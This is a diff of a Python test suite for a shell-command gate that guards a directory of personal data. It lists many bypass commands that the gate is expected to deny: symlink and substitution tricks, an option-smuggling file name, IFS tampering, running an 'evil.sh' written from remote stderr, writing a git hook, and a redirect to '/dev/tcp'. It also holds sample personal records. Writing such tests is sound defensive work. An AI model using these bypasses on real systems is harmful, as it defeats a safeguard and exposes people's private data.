@@ -3223,6 +3223,18 @@ class TestPlainSubstitutions(Base):
         (self.work / "x.log").write_text("a\n", encoding="utf-8")
         (self.work / "plain").mkdir()
         (self.work / "plain" / "b.log").write_text("b\n", encoding="utf-8")
+        (self.work / "fl").symlink_to("../Sensitive-data/people.csv")  # a link to a FILE in the sensitive directory
+        (self.work / "dd").mkdir()
+        (self.work / "dd" / "ln").write_text("x\n", encoding="utf-8")
+        (self.work / "ff").mkdir()
+        (self.work / "ff" / "--files0-from=files0").write_text("x\n", encoding="utf-8")
+        (self.work / "files0").write_bytes(b"../Sensitive-data/people.csv\0")
+        (self.work / "pii").mkdir()  # a data file whose CONTENT the gate refuses (personal data)
+        (self.work / "pii" / "people.csv").write_text(
+            "imie,nazwisko,email,pesel,telefon\nJan,Kowalski,jan.kowalski@example.com,44051401359,+48 501 234 567\n"
+            "Anna,Nowak,anna.nowak@example.com,02070803628,+48 602 111 222\n",
+            encoding="utf-8",
+        )
         (self.root / "other").mkdir()
         (self.root / "other" / "ln2").symlink_to("../Sensitive-data/people.csv")  # a link in a directory that holds nothing else
 
@@ -3259,11 +3271,65 @@ class TestPlainSubstitutions(Base):
             with self.subTest(command):
                 self.deny(command)
 
+    def test_the_operands_next_to_a_process_substitution_are_judged(self):
+        for command in (
+            "cat <(echo a) fl", "cat -n <(echo a) fl", "cat <(echo a) fl x.log", "cat x.log <(echo a) fl", "grep -r x <(echo a) ln",
+            "grep -r x <(echo a) ..", "diff <(echo a) fl", "diff -r <(echo a) ln", "cat <(echo a) <(echo b) fl", "cat <(echo a) pii/people.csv",
+            "sort <(echo a) fl", "wc -l <(echo a) fl", "sed -n p <(echo a) fl", "head -1 $(echo a) $(echo b) fl",
+        ):
+            with self.subTest(command):
+                self.deny(command, "zsh")
+                self.deny(command, "bash")
+        for command in (
+            "while read l ; do cat $l ; done < <(ls)", "while read l ; do cat $l ; done < <(echo x.log)", "cat < <(echo x.log)",
+            "echo $((1)) ; cat <(echo a) fl", "cat $((1)) fl",
+        ):
+            with self.subTest(command):
+                self.deny(command, "zsh")
+                self.deny(command, "bash")
+        self.allow("cat <(echo a) x.log")
+
+    def test_the_stderr_of_a_remote_receiver_is_never_a_file(self):
+        for command in (
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; sh evil.sh",
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; bash evil.sh",
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; python3 evil.sh",
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; awk -f evil.sh x.log",
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; sed -f evil.sh x.log",
+            "v=x.log ; ssh srv 'echo cat fl >&2' < $v 2> evil.sh | piigate text ; chmod +x evil.sh ; ./evil.sh",
+            "v=x.log ; ssh srv 'q' < $v 2> .git/hooks/pre-commit | piigate text",
+            "v=x.log ; ssh srv 'q' < $v 2> ln/new | piigate text",
+            "v=x.log ; ssh srv 'q' < $v 2> /dev/tcp/h/1 | piigate text",
+            "v=x.log ; ssh srv 'q' < $v 2> err.txt | piigate text",
+            "v=x.log ; docker exec -i db psql < $v 2> err.txt | piigate text",
+        ):
+            with self.subTest(command):
+                self.deny(command, "zsh")
+                self.deny(command, "bash")
+
+    def test_the_file_a_remote_receiver_reads_has_a_known_name_that_is_judged(self):
+        for command in (
+            "ssh srv 'q' < $UNK 2>&1 | piigate text",
+            "v=$(echo fl) ; ssh srv 'q' < $v 2>&1 | piigate text",
+            "read v <<< fl ; ssh srv 'q' < $v 2>&1 | piigate text",
+            "v=${x:-fl} ; ssh srv 'q' < $v 2>&1 | piigate text",
+            "v=fl ; ssh srv 'q' < $v 2>&1 | piigate text",
+            "v=pii/people.csv ; ssh srv 'q' < $v 2>&1 | piigate text",
+            "v=ln/people.csv ; docker exec -i db psql < $v 2>&1 | piigate text",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text | xargs cat",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate table --out x",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text >&2",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text | sort -o f",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text | tee f",
+        ):
+            with self.subTest(command):
+                self.deny(command, "zsh")
+                self.deny(command, "bash")
+
     def test_a_path_lister_in_a_substitution(self):
         for command in (
             "cat $(grep -rl foo logs)",
             "cat $(grep -rl foo plain)",
-            "cat $(grep -rl foo .)",  # `grep -r` does not follow the link `ln` it meets
             "cat $(grep -r -l foo logs plain)",
             "cat $(grep -l foo --include=*.log logs/a.log)",
             "grep -n foo $(ls -t plain/*.log | head -1)",
@@ -3272,12 +3338,14 @@ class TestPlainSubstitutions(Base):
             "cat $(rg --files-with-matches foo logs)",
             "tail -5 logs/$(ls logs | tail -1)",
             "cat logs/$(ls logs | grep a | tail -1)",
-            "cat `ls logs | tail -1`",
-            "cat $(ls logs 2>/dev/null | sort | uniq | head -1)",
+            "cat ./logs/$(ls ./logs | tail -1)",
+            "cat logs/`ls logs | tail -1`",
+            "cat logs/$(ls logs 2>/dev/null | sort | uniq | head -1)",
             "d=logs ; cat $d/$(ls $d | tail -1)",
             "d=plain ; cat $(ls -t $d/*.log | tail -1)",
             "cat $(grep -l foo x.log logs/a.log)",
-            "cd plain && cat $(ls | tail -1)",
+            "cat $(ls -t *.log | head -1)",
+            "cat $(ls -d .)",
         ):
             with self.subTest(command):
                 self.allow(command)
@@ -3334,6 +3402,31 @@ class TestPlainSubstitutions(Base):
             "PATH=/tmp:$PATH ; cat $(ls logs)",
             "cat $(ls logs | tail -1) | xargs cat",
             "xargs cat <<< $(ls ln)",
+            "grep -r x $(ls dd)",  # bare names are read where the command runs, not in `dd`
+            "cat $(ls dd)",
+            "cd dd ; cat $(ls ../dd)",
+            "sort $(ls ff)",  # a file called `--files0-from=files0`
+            "mkdir ff2 ; touch \"ff2/--files0-from=files0\" ; sort $(ls ff2)",
+            "mkdir ff2 && touch ff2/a && cat $(ls ff2)",
+            "IFS=. ; cat $(ls logs)",
+            "IFS=. ; cat logs/$(ls logs)",
+            "export IFS=. ; cat $(ls logs)",
+            "declare IFS=. ; cat $(ls logs)",
+            "local IFS=. ; cat $(grep -rl foo logs)",
+            "cat pii/$(ls pii)",  # the content of a file it may print is judged like an operand
+            "cat $(grep -rl Jan pii)",
+            "cat $(grep -rl Jan .)",
+            "cat $(rg -l Jan pii)",
+            "cat $(ls -t pii/*.csv | head -1)",
+            "cat $(ls pii/*)",
+            "cat $(grep -l Jan pii/people.csv)",
+            "cat $(ls fl)",
+            "cat $(ls -d fl)",
+            "echo $(case a in a) cat " + "../Sensitive-data/people.csv;; esac)",
+            "cat $(case a in a) cat ../Sensitive-data/people.csv;; esac)",
+            "echo $(case a in (a) cat ../Sensitive-data/people.csv;; esac)",
+            "echo $( (cat ../Sensitive-data/people.csv) )",
+            "echo `case a in a) cat ../Sensitive-data/people.csv;; esac`",
         ):
             with self.subTest(command):
                 self.deny(command)
@@ -3354,9 +3447,9 @@ class TestPlainSubstitutions(Base):
     def test_a_remote_receiver_of_a_file_whose_output_goes_through_piigate(self):
         for command in (
             "v=x.log ; ssh srv 'q' < $v 2> /dev/null | piigate text",
-            "v=x.log ; ssh srv 'q' < $v 2> err.txt | piigate text",
             "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text | sed -n 1p",
-            "v=x.log ; ssh srv 'q' < $v 2> err.txt | piigate table | head",
+            "v=x.log ; ssh srv 'q' < $v 2> /dev/null | piigate table | head -3",
+            "v=x.log ; ssh srv 'q' < $v 2>&1 | piigate text | head -3 | wc -l",
             "v=x.log ; docker exec -i db psql -U u -d d < $v 2>&1 | piigate text",
             "v=x.log ; docker compose exec -T db psql -U u -d d < $v 2>&1 | piigate table",
             "v=x.log ; docker exec -i -w /app db python3 -c 'print(1)' < $v 2>&1 | piigate text",
